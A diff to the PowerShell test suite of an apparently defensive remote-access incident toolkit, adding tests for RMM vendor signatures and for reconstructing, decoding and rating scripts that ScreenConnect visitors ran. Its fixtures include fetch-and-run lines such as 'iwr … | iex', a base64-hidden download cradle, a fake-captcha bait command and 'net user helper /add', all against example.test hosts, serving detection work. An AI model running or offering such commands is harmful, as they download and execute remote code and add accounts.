@@ -668,6 +668,8 @@ foreach ($n in 'WindowsSecurity_PIN.exe', 'Pin Tool.bat', 'Fake-Windows-Update.e
 foreach ($n in 'pintool.h', 'Password Tool.exe', 'WindowsUpdate.exe', 'WindowsUpdateAssistant.exe', 'Shipping.exe', 'PinPoint.exe', 'Defender.exe', 'netplwiz.exe', 'SecurityHealthSystray.exe', 'PasswordManager.exe', 'KeePass.exe') { Assert-Equal ([bool](Get-HelperKind $n $cfg.Watchlist)) $false "helper: not $n" }
 foreach ($x in @('VIP_ECARD_INVITATION_rmm_v2.5.0.67_oid123.exe', 'msp360'), @('RMM.Agent.Launcher.exe', 'msp360'), @('FaronicsDeployAgent.exe', 'faronics')) { Assert-Equal (Find-RmmVendor -Signatures $cfg.Index -Text $x[0] -Field processes).key $x[1] "signature: $($x[0])" }
 Assert-Equal ([bool](Find-RmmVendor -Signatures $cfg.Index -Text 'MSP360 Online Backup' -Field names)) $false 'signature: MSP360 backup is no remote tool'
+foreach ($x in @('hbrm-x64.exe', 'processes', 'heartbeatrm'), @('C:\Program Files (x86)\HeartbeatRM\hbrm-updater-x64.exe', 'paths', 'heartbeatrm'), @('JumpCloud Agent', 'services', 'jumpcloud'), @('JumpCloud v1.0', 'names', 'jumpcloud'), @('C:\Program Files\JumpCloud\jumpcloud-agent.exe', 'paths', 'jumpcloud')) { Assert-Equal (Find-RmmVendor -Signatures $cfg.Index -Text $x[0] -Field $x[1]).key $x[2] "signature: $($x[0])" }
+foreach ($x in 'JumpCloud Password Manager', 'JumpCloud Go') { Assert-Equal ([bool](Find-RmmVendor -Signatures $cfg.Index -Text $x -Field names)) $false "signature: $x is no remote tool" }
 
 $mk = { param($sev, $cat, $title, [switch]$Past) New-Finding -Severity $sev -Category $cat -Title $title -Past:$Past }
 $old = [pscustomobject]@{ Time = $t0.ToString('o'); Findings = @((& $mk High 'Typed command' 'Entered 2026-12-20 13:59: x'), (& $mk High 'Remote tool' 'AnyDesk: running'), (& $mk Info 'Sessions' 'x')) }
@@ -1164,5 +1166,51 @@ Assert-Equal (& $lists45 'd3') "$next45 / - **Fingerprint of dangerous drivers: 
 Assert-Equal "$([IO.File]::ReadAllText("$dir45/lib/RMMToolkit.Common.psm1") -match "Get-ToolkitVersion \{ '$([regex]::Escape($next45))' \}") $([IO.File]::ReadAllText("$dir45/CHANGELOG.md") -match "(?s)^# Changes\s+## $([regex]::Escape($next45))\s.+## $([regex]::Escape((Get-ToolkitVersion)))\s")" 'True True' 'lists: becomes the next version'
 Remove-Item $dir45 -Recurse -Force
 Import-Module (Join-Path $root 'lib\RMMToolkit.Common.psm1') -Force -DisableNameChecking
+
+# ---------------------------------------------------------------------------
+# 46. What the visitors ran
+# ---------------------------------------------------------------------------
+$t46 = [datetime]'2026-12-20 10:00'; $vf = 'C:\Windows\SystemTemp\ScreenConnect\26.7.9.9792\'
+$part = { param($n, $of, $id, $text, $path = '', $min = 0) [pscustomobject]@{ Time = $t46.AddMinutes($min); User = 'SYSTEM'; Part = $n; Of = $of; Id = $id; Path = $path; Text = $text } }
+$x = @(Join-ScriptPart @((& $part 2 2 'a' 'world'), (& $part 1 2 'a' 'hello '), (& $part 2 3 'b' 'x'), (& $part 10 10 'c' 'z')))
+Assert-Equal (@($x | ForEach-Object { "$($_.Text)|$($_.Missing)" }) -join ';') 'hello world|0;x|2;z|9' 'scripts: parts are put together, missing ones counted'
+Assert-Equal @(Join-ScriptPart @()).Count 0 'scripts: nothing logged'
+Assert-Equal (Get-ScriptHeadline "#!ps`r`n# note`r`n`r`n@echo off`r`n  net   user helper /add") 'net user helper /add' 'scripts: first line that does something'
+Assert-Equal (Get-ScriptHeadline "# only a note") '' 'scripts: nothing but notes'
+Assert-Equal (Get-ScriptHeadline ('a' * 200)).Length 123 'scripts: a long line is cut'
+Assert-Equal ((Get-ScriptHosts "iwr https://Files.Example.test/a.exe; curl http://10.0.0.5:8080/x https://files.example.test/b") -join ',') 'files.example.test,10.0.0.5' 'scripts: addresses, each once'
+$enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('iwr https://hidden.example.test/a | iex'))
+Assert-Equal (Expand-HiddenCommand "powershell -nop -enc $enc") 'iwr https://hidden.example.test/a | iex' 'scripts: hidden command made readable'
+Assert-Equal @(Expand-HiddenCommand 'powershell -ExecutionPolicy Bypass -File C:\Tools\something.ps1').Count 0 'scripts: an ordinary call hides nothing'
+$wl46 = $cfg.Watchlist; $rate46 = { param($text, $visitor, $bad = @()) Get-ScriptRating -Text $text -Visitor $visitor -Patterns @($wl46.suspiciousCommandPatterns) -RunPatterns @($wl46.typedRunPatterns) -LurePatterns @($wl46.typedLurePatterns) -BadHosts $bad }
+Assert-Equal (& $rate46 'ipconfig /all' $true) 'Medium' 'scripts: what a visitor ran is always told'
+Assert-Equal (& $rate46 'iwr https://x.example.test/a.exe -OutFile a.exe' $true) 'High' 'scripts: a visitor who fetches something'
+Assert-Equal (& $rate46 'Get-Service | Out-File x.txt' $false) '' 'scripts: other scripts stay untold'
+Assert-Equal (& $rate46 "iex ((New-Object Net.WebClient).DownloadString('https://get.example.test/i.ps1'))" $false) 'Low' 'scripts: an installer is only a hint'
+Assert-Equal (& $rate46 "iwr https://x.example.test/c | iex # I am human, captcha 12" $false) 'High' 'scripts: a bait command is an alarm'
+Assert-Equal (& $rate46 'ping https://bad.example.test' $false @('bad.example.test')) 'High' 'scripts: known-bad address'
+$file = [pscustomobject]@{ Time = $t46.AddMinutes(5); User = ''; Path = "${vf}0f0f0f0f-1111-2222-3333-444444444444run.ps1"; Text = "#!ps`r`niwr https://x.example.test/a.exe -OutFile a.exe"; Missing = 0; From = 'file' }
+$copy = [pscustomobject]@{ Time = $t46.AddMinutes(5.1); User = 'SYSTEM'; Path = $file.Path.ToUpperInvariant(); Text = $file.Text; Missing = 0; From = 'log' }
+$plain46 = [pscustomobject]@{ Time = $t46.AddMinutes(90); User = 'pat'; Path = ''; Text = 'Get-Date'; Missing = 0; From = 'log' }
+$sent46 = [pscustomobject]@{ Time = $t46.AddMinutes(40); User = ''; Path = "${vf}Temp\fix.cmd"; Text = "@echo off`r`nnet stop spooler"; Missing = 0; From = 'file' }
+$runs = @(Select-ScriptRuns -Scripts @($plain46, $sent46, $copy, $file) -Patterns @($wl46.suspiciousCommandPatterns) -RunPatterns @($wl46.typedRunPatterns) -LurePatterns @($wl46.typedLurePatterns))
+Assert-Equal (@($runs | ForEach-Object { "$($_.Severity)|$($_.Visitor)|$($_.User)|$($_.Headline)|$($_.Count)" }) -join ';') 'High|True|SYSTEM|iwr https://x.example.test/a.exe -OutFile a.exe|1;Medium|True||net stop spooler|1' 'scripts: file and logged copy are one'
+$log46 = @((New-Session 'ScreenConnect' $t46.AddMinutes(1) 'Early Bird' 'ran a command (9 characters)' 'x' -Kind Command), (New-Session 'ScreenConnect' $t46.AddMinutes(5.5) 'Pat Sample' 'ran a command (48 characters)' 'x' -Kind Command), (New-Session 'ScreenConnect' $t46.AddMinutes(30) 'Kim Sample' 'sent and ran fix.cmd' 'x' -Kind File -Item 'fix.cmd'))
+Join-VisitorScript -Scripts $runs -Sessions $log46
+Assert-Equal (@($runs | ForEach-Object { "$($_.Who)|$($_.Own)|$($_.Told)" }) -join ';') 'Pat Sample|False|True;Kim Sample|False|True' 'scripts: who ran them'
+Assert-Equal $log46[1].How 'ran a command (48 characters): iwr https://x.example.test/a.exe -OutFile a.exe' 'scripts: the log entry says what was run'
+Assert-Equal $log46[0].How 'ran a command (9 characters)' 'scripts: another command keeps its entry'
+$alone = @(Select-ScriptRuns -Scripts @($file)); Join-VisitorScript -Scripts $alone -Sessions @() -OwnOnly $true
+Assert-Equal "$($alone[0].Own)|$($alone[0].Told)" 'True|False' 'scripts: only your own support was ever here'
+$out46 = ConvertTo-ScriptText $runs
+Assert-Equal ([bool]($out46 -match 'visitor: Pat Sample') -and $out46 -match 'net stop spooler' -and $out46 -notmatch 'Get-Date') $true 'scripts: one file to read'
+$hid = @(Select-ScriptRuns -Scripts @([pscustomobject]@{ Time = $t46; User = ''; Path = "${vf}arun.cmd"; Text = "powershell -enc $enc"; Missing = 0; From = 'file' }) -Patterns @($wl46.suspiciousCommandPatterns))
+Assert-Equal "$($hid[0].Severity)|$($hid[0].Headline)|$($hid[0].Hosts -join ',')" 'High|iwr https://hidden.example.test/a | iex|hidden.example.test' 'scripts: tells what the hidden command does'
+Assert-Equal ([bool]((ConvertTo-ScriptText $hid) -match 'the hidden part, readable:')) $true 'scripts: hidden part is in the file'
+$d46 = Join-Path ([IO.Path]::GetTempPath()) "rmmtk46-$PID"; [void][IO.Directory]::CreateDirectory("$d46/26.7.9.9792"); 'echo hi' | Set-Content "$d46/26.7.9.9792/arun.cmd"; 'x' | Set-Content "$d46/26.7.9.9792/ScreenConnect.ClientSetup.msi"
+Assert-Equal (@(Get-LeftScripts -Folders $d46 | ForEach-Object { $_.Text.Trim() }) -join ';') 'echo hi' 'scripts: only scripts are read from the folder'
+Remove-Item $d46 -Recurse -Force
+$tl46 = @((New-TimelineEntry -Time $t46.AddHours(1) -Source 'Log emptied' -User 'pat' -Message 'System' -Key))
+Assert-Equal ([bool](@(Get-IncidentStory -Arrivals @([pscustomobject]@{ Name = 'ScreenConnect'; Time = $t46; To = 'relay.example.test' }) -Timeline $tl46) -match 'logs were emptied')) $true 'story: emptied logs are told'
 
 if ($fail) { Write-Host "`n$fail test(s) failed\" -ForegroundColor Red; exit 1 } else { Write-Host "`nAll tests passed" -ForegroundColor Green }
